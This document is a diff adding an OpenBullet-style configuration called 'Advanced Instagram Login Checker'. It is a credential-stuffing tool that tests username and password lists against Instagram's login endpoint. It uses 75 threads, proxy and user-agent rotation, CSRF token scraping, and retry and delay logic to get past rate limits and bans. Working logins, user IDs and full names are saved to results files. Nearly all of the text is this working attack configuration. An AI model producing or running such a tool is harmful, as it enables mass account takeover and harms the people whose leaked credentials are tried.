@@ -1,0 +1,173 @@
+[CONFIG]
+Name=Advanced Instagram Login Checker
+Author=OpenBullet Community
+Version=2.0
+Description=Multi-step Instagram authentication with advanced error handling
+Threads=75
+Timeout=25
+ProxyRotation=RoundRobin
+UserAgentRotation=true
+MaxRetries=3
+DelayBetweenRequests=1500
+
+[GLOBAL]
+BASE_URL=https://www.instagram.com
+API_URL=https://www.instagram.com/api
+TIMESTAMP=TIMESTAMP()
+RETRY_DELAY=2000
+MAX_RETRY_COUNT=3
+
+[REQUEST:get_csrf]
+URL={BASE_URL}/
+METHOD=GET
+HEADERS=
+    User-Agent: {useragent}
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+    Accept-Language: en-US,en;q=0.5
+    Accept-Encoding: gzip, deflate, br
+    Connection: keep-alive
+    Upgrade-Insecure-Requests: 1
+SAVE_RESPONSE=csrf_page
+EXPECTED_STATUS=200
+
+[PARSE:csrf_token]
+SOURCE=csrf_page
+PATTERN=csrf_token[\"\\s]*:[\\s\"]*([^\"',\\s}]+)
+SAVE_AS=csrf_token
+REQUIRED=true
+
+[REQUEST:login_attempt]
+URL={BASE_URL}/accounts/login/ajax/
+METHOD=POST
+HEADERS=
+    Content-Type: application/x-www-form-urlencoded
+    X-CSRFToken: {csrf_token}
+    X-Instagram-AJAX: 1
+    X-IG-App-ID: 936619743392459
+    X-IG-WWW-Claim: hmac.AR0Pl...
+    User-Agent: {useragent}
+    Accept: */*
+    Accept-Language: en-US,en;q=0.9
+    Accept-Encoding: gzip, deflate, br
+    X-Requested-With: XMLHttpRequest
+    Origin: {BASE_URL}
+    Connection: keep-alive
+    Referer: {BASE_URL}/
+BODY=enc_password=#pwd={password}:{timestamp}&username={username}
+SAVE_RESPONSE=login_response
+EXPECTED_STATUS=200
+
+[PARSE:login_data]
+SOURCE=login_response
+PATTERN="authenticated"\\s*:\\s*(true|false)
+SAVE_AS=authenticated
+PATTERN="userId"\\s*:\\s*"([^"]+)"
+SAVE_AS=user_id
+PATTERN="full_name"\\s*:\\s*"([^"]+)"
+SAVE_AS=full_name
+PATTERN="message"\\s*:\\s*"([^"]+)"
+SAVE_AS=error_message
+
+[LOGIC:main_validation]
+# Check if CSRF token was extracted
+IF csrf_token NOT EXISTS
+    LOG "Failed to extract CSRF token for " + username
+    SET_RESULT FAIL
+    EXIT
+END
+
+LOG "CSRF token extracted successfully"
+
+# Validate login response
+IF authenticated == "true"
+    LOG "Login successful for " + username
+    LOG "User ID: " + user_id
+    LOG "Full Name: " + full_name
+    SET_RESULT SUCCESS
+    SAVE_DATA username,password,user_id,full_name
+
+ELSE IF login_response CONTAINS "checkpoint_required"
+    LOG "Checkpoint required for " + username
+    SET_RESULT CUSTOM checkpoint
+
+ELSE IF login_response CONTAINS "rate_limit"
+    LOG "Rate limit hit - delaying..."
+    DELAY 30000
+    SET_RESULT BAN
+
+ELSE IF login_response CONTAINS "Please wait"
+    LOG "Temporary ban detected"
+    SET_RESULT BAN
+
+ELSE IF error_message CONTAINS "password"
+    LOG "Invalid password for " + username
+    SET_RESULT FAIL
+
+ELSE IF error_message CONTAINS "username"
+    LOG "Invalid username: " + username
+    SET_RESULT FAIL
+
+ELSE IF login_response STATUS 429
+    LOG "Too many requests - retrying with delay"
+    DELAY RANDOM(10000, 30000)
+    RETRY
+
+ELSE IF login_response STATUS 500
+    LOG "Server error - retrying"
+    RETRY
+
+ELSE
+    LOG "Unknown response for " + username
+    LOG "Response: " + login_response
+    LOG "Error: " + error_message
+    SET_RESULT FAIL
+END
+
+[LOGIC:retry_handler]
+SET retry_count = 0
+WHILE retry_count < MAX_RETRY_COUNT
+    IF login_response STATUS 500 OR login_response STATUS 429
+        INCREMENT retry_count
+        LOG "Retry attempt " + retry_count + " for " + username
+        DELAY RETRY_DELAY
+        EXECUTE login_attempt
+    ELSE
+        BREAK
+    END
+END
+
+[FUNCTION:validate_credentials]
+INPUT=username,password
+CODE=
+    if not username or not password:
+        return False
+    if len(username) < 3 or len(password) < 6:
+        return False
+    return True
+END
+
+[FUNCTION:encrypt_password]
+INPUT=password,timestamp
+CODE=
+    # Simplified Instagram password encryption
+    # Real implementation would use proper encryption
+    return f"#pwd={password}:{timestamp}"
+END
+
+[OUTPUT:success_results]
+FORMAT=JSON
+FIELDS=username,password,user_id,full_name,timestamp
+FILE=results/success_{timestamp}.json
+CONDITION=authenticated == "true"
+
+[OUTPUT:failed_results]
+FORMAT=CSV
+FIELDS=username,password,error_message,timestamp
+FILE=results/failed_{timestamp}.csv
+CONDITION=authenticated != "true"
+
+[OUTPUT:checkpoint_results]
+FORMAT=JSON
+FIELDS=username,password,timestamp
+FILE=results/checkpoint_{timestamp}.json
+CONDITION=login_response CONTAINS "checkpoint_required"
